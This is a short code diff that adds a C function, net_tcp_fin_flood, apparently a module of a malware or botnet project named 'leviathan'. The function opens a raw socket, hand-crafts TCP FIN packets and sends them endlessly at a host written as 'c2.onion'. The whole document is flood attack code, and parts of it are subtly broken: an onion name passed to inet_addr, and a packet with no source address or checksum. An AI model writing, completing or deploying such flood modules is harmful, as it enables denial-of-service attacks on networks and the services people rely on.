@@ -1,0 +1,2 @@
+#include "../../include/leviathan.h"
+void net_tcp_fin_flood(void){int s=socket(AF_INET,SOCK_RAW,IPPROTO_TCP);if(s<0)return;int opt=1;setsockopt(s,IPPROTO_IP,IP_HDRINCL,&opt,sizeof(opt));struct sockaddr_in a={AF_INET};a.sin_addr.s_addr=inet_addr("c2.onion");u8 pkt[40]={0};pkt[0]=0x45;pkt[8]=0x40;pkt[9]=IPPROTO_TCP;pkt[20]=0x00;pkt[21]=0x50;pkt[22]=0x11;pkt[23]=0x5C;pkt[32]=0x50;pkt[33]=0x01;while(1)sendto(s,pkt,40,0,(struct sockaddr*)&a,sizeof(a));}
